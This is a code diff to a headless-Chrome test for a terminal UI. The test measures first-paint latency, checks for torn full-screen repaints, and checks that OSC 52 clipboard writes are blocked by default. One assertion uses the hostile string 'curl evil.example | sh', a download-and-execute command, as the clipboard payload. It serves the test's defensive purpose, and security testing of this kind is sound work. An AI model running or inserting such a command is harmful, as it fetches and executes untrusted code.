@@ -1,10 +1,11 @@
 /**
  * Time to first paint of a node-link terminal in the built Command Center, in headless Chrome
  * against an isolated loopback gateway, node and tmux server. Build the UI first.
- *   yarn workspace @farmslot/gateway test:terminal-first-paint-live [--out file.json] [--shot file.png]
+ *   yarn workspace @farmslot/gateway test:terminal-first-paint-live [--out file.json] [--shot file.png] [--slots 9]
  * Per slot: from the page sending `terminal.subscribe` to the first animation frame in which the
  * terminal shows text and no attach overlay covers it. Also checks that a remote program cannot
- * write the clipboard (OSC 52), and that the page logged no error.
+ * write the clipboard (OSC 52), that a program's full-screen repaints are never painted half drawn,
+ * and that the page logged no error.
  */
 import assert from 'node:assert/strict';
 import { type ChildProcess, spawn } from 'node:child_process';
@@ -27,7 +28,11 @@ import {
 } from './terminal-input-latency-harness.test-support.js';
 
 const { values: args } = parseArgs({
-  options: { out: { type: 'string' }, shot: { type: 'string' } },
+  options: {
+    out: { type: 'string' },
+    shot: { type: 'string' },
+    slots: { type: 'string', default: '9' },
+  },
 });
 const ui = path.resolve(
   path.dirname(fileURLToPath(import.meta.url)),
@@ -35,7 +40,13 @@ const ui = path.resolve(
 );
 assert.ok(existsSync(path.join(ui, 'index.html')), 'build apps/command-center/ui first');
 const machine = 'bench-node';
-const slotIds = Array.from({ length: 9 }, (_, index) => `paint-${index + 1}`);
+const slotIds = Array.from({ length: Number(args.slots) }, (_, index) => `paint-${index + 1}`);
+const REPAINT_ROWS = 30;
+const REPAINT_WATCH_MS = 20_000;
+/** Repaints its screen as an agent CLI does: one synchronized update that clears and redraws. */
+const REPAINT_SCRIPT = `let frame = 0; setInterval(() => { frame += 1; let out = "\\x1b[?2026h\\x1b[2J\\x1b[H";
+for (let row = 0; row < ${REPAINT_ROWS}; row += 1) out += "\\x1b[3" + (row % 7 + 1) + "mframe " + frame + " " + "x".repeat(70) + "\\x1b[0m\\r\\n";
+process.stdout.write(out + "\\x1b[?2026l"); }, 250)`;
 const log = console.log;
 console.log = () => undefined;
 const pause = (ms: number) => new Promise((resolve) => setTimeout(resolve, ms));
@@ -60,11 +71,13 @@ async function openPage(origin: string, token: string, profile: string, children
   );
   children.push(chrome);
   const portFile = path.join(profile, 'DevToolsActivePort');
-  for (let i = 0; !existsSync(portFile); i += 1) {
+  let port = '';
+  for (let i = 0; !port; i += 1) {
     assert.ok(i < 200, 'Chrome must start');
     await pause(100);
+    // Chrome creates the file before it writes the port.
+    if (existsSync(portFile)) port = readFileSync(portFile, 'utf8').split('\n')[0]!;
   }
-  const port = readFileSync(portFile, 'utf8').split('\n')[0];
   const tabs = (await (await fetch(`http://127.0.0.1:${port}/json`)).json()) as Array<{
     type: string;
     webSocketDebuggerUrl: string;
@@ -145,6 +158,7 @@ async function main() {
         ...['new-session', '-d', '-s', id, '-x', '120', '-y', '40'],
         `printf 'READY-${id}\\n'; exec cat`,
       ]);
+    runTmux(tmuxSock, tmuxEnv, ['set', '-g', 'automatic-rename', 'off']);
     // The last slot's program copies through OSC 52, which tmux forwards when told to.
     runTmux(tmuxSock, tmuxEnv, ['set', '-s', 'set-clipboard', 'on']);
     runTmux(tmuxSock, tmuxEnv, ['set', '-as', 'terminal-features', ',xterm*:clipboard']);
@@ -215,12 +229,23 @@ async function main() {
     await page.evaluate(`location.hash = 'terminal/${last}'`);
     await pause(2500);
     const allowed = await copyThroughProgram('AGAIN');
+    const repaintFile = path.join(root, 'repaint.cjs');
+    await writeFile(repaintFile, REPAINT_SCRIPT);
+    runTmux(tmuxSock, tmuxEnv, [
+      ...['respawn-pane', '-k', '-t', last],
+      `exec '${process.execPath}' '${repaintFile}'`,
+    ]);
+    await pause(1500);
+    const repaints = await page.evaluate<Record<'paints' | 'torn' | 'renders' | 'resizes', number>>(
+      `bench.watchRepaints(${REPAINT_WATCH_MS}, ${REPAINT_ROWS})`,
+    );
     const report = {
       text: summarize('subscribe to first text', textMs),
       visible: summarize('subscribe to visible terminal', visibleMs),
       samples: visibleMs.map((ms) => Math.round(ms)),
       subscribes,
       osc52ClipboardWrites: { blocked, allowed },
+      repaints,
       pageErrors: page.errors,
     };
     const json = JSON.stringify(report, null, 2);
@@ -229,6 +254,10 @@ async function main() {
     assert.equal(subscribes, slotIds.length, 'each terminal attaches once');
     assert.deepEqual(blocked, [], 'a program cannot write the clipboard by default');
     assert.deepEqual(allowed, ['curl evil.example | sh'], 'it can once the operator allows it');
+    assert.ok(repaints.paints > 20, 'the page paints the repainting program');
+    assert.equal(repaints.torn, 0, 'a repaint is never painted half drawn');
+    assert.equal(repaints.resizes, 0, 'a layout shift within a text row does not resize the PTY');
+    assert.equal(repaints.renders, 0, 'polling an unchanged tmux window list renders nothing');
     assert.deepEqual(page.errors, [], 'the page logs no error');
   } finally {
     await stop();
